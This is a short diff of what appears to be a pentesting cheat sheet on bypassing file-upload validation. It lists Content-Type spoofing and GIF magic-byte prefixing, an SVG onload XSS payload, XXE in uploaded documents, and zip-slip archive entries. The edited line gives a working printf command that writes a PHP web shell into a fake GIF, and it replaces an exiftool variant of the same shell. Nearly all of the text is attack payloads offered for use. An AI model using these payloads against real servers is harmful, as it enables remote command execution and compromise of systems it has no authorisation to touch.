@@ -53,7 +53,7 @@ shell.php.  shell.php::$DATA   (Windows)
 
 - `Content-Type` header: `image/png`, `image/gif`, `text/plain` — set it to whatever the validator wants
 - Magic bytes: prefix `GIF89a;` before the PHP, or a real PNG header plus payload in a comment chunk
-- Polyglot: a valid image that is also valid PHP/JS (`exiftool -Comment='<?php system($_GET["c"]); ?>' img.jpg`)
+- Polyglot: a valid image that is also valid PHP/JS — `printf 'GIF89a;<?php system($_GET["c"]); ?>' > p.gif` (exiftool is not in the image; the GIF89a prefix is the whole trick)
 - SVG: `<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)">` — XSS when served inline
 - XXE in an uploaded XML/SVG/DOCX
 - Zip with a `../../` entry (zip-slip) or a symlink entry
